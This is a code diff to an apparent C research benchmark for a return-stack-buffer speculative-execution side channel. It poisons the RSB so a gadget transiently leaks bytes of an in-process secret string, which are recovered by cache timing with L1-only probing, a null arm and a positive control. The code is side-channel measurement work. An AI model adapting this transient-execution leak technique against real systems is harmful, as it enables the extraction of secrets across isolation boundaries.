@@ -8,6 +8,11 @@
  * entry and transiently executes the gadget.  Multi-byte: the gadget leaks
  * secret_str[leak_index]; each byte is recovered from the probe argmax.
  * A null arm (benign gadget) and positive control make the verdict rigorous.
+ *
+ * Transient isolation: poison_rsb architecturally executes the gadget, so after
+ * poisoning probe[secret] is evicted from L1D with inlined branch-free congruent
+ * loads (the RSB is untouched) and scoring is L1-only.  A hit then requires a
+ * transient RSB redirect, not the architectural poisoning touch.
  */
 #include "bench.h"
 
@@ -48,10 +53,11 @@ static void poison_rsb(void) {
 }
 
 /* Victim: a return whose RSB prediction was poisoned.  Architecturally it
- * returns to its caller; transiently the RSB may redirect to the gadget. */
+ * returns to its caller; transiently the RSB may redirect to the gadget.  The
+ * noinline call is itself a compiler memory barrier, so an empty body suffices
+ * to emit the predicted return. */
 __attribute__((noinline))
 static void victim_return(void) {
-  asm volatile("" ::: "memory");
 }
 
 static int read_byte(int idx, const sc_geom_t *g, uint32_t tries,
@@ -66,9 +72,11 @@ static int read_byte(int idx, const sc_geom_t *g, uint32_t tries,
     sc_fence();
     rsb_gadget = gadget_secret;
     poison_rsb();      /* fill RSB with gadget targets */
+    sc_evict_l1_line(&probe_array[(uintptr_t)(uint8_t)secret_str[leak_index]
+                                  * SC_PROBE_STRIDE], g);
     victim_return();   /* speculative return may hit poisoned RSB */
     sc_fence();
-    sc_probe_array(probe_array, g, &atk, 0x51de + t);
+    sc_probe_array_l1(probe_array, g, &atk, 0x51de + t);
     atk.rounds++;
   }
   int best = sc_argmax(&atk);
@@ -99,7 +107,7 @@ int main(void) {
     sc_fence();
     gadget_secret();
     sc_fence();
-    sc_probe_array(probe_array, &g, &pos, 0xb0b + r);
+    sc_probe_array_l1(probe_array, &g, &pos, 0xb0b + r);
     pos.rounds++;
   }
   int pos_ok = pos.hits[expect] >= R / 2;
@@ -128,17 +136,21 @@ int main(void) {
     sc_fence();
     rsb_gadget = gadget_secret;
     poison_rsb();
+    sc_evict_l1_line(&probe_array[(uintptr_t)(uint8_t)secret_str[leak_index]
+                                  * SC_PROBE_STRIDE], &g);
     victim_return();
     sc_fence();
-    sc_probe_array(probe_array, &g, &atk, 0x2222 + r);
+    sc_probe_array_l1(probe_array, &g, &atk, 0x2222 + r);
     atk.rounds++;
     sc_evict_capacity(&g);
     sc_fence();
     rsb_gadget = gadget_null;
     poison_rsb();
+    sc_evict_l1_line(&probe_array[(uintptr_t)(uint8_t)secret_str[leak_index]
+                                  * SC_PROBE_STRIDE], &g);
     victim_return();
     sc_fence();
-    sc_probe_array(probe_array, &g, &nul, 0x3333 + r);
+    sc_probe_array_l1(probe_array, &g, &nul, 0x3333 + r);
     nul.rounds++;
   }
   sc_decision_t d = sc_decide(&atk, &nul, expect, pos_ok);
